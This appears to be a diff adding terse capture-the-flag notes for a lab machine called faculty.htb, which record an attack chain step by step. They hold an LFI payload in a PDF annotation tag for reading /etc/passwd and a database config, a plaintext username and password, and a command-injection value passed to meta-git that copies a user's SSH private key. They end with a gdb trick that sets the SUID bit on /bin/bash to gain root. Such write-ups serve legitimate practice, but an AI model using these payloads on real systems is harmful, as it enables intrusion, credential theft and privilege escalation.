@@ -1,0 +1,16 @@
+--> faculty.htb/admin
+mpsf [LFI]: <annotation file="{fname}" content="{fname}" icon="Graph" title="Attached File: {fname}" pos-x="195" />
+--> URL Encode, To Base64
+file: /etc/passwd
+file: /var/www/scheduling/admin/db_connect.php
+
+user: gbyolo
+pass: Co.met06aci.dly53ro.per
+
+sudo -u developer meta-git clone 'sss||cat ~/.ssh/id_rsa > /tmp/id_rsa'
+
+developer$ ps -eaf | grep python
+developer$ gdb -p <process-id> 
+(gdb) call (void)system("chmod u+s /bin/bash")
+(gdb) quit
+developer$ bash -p
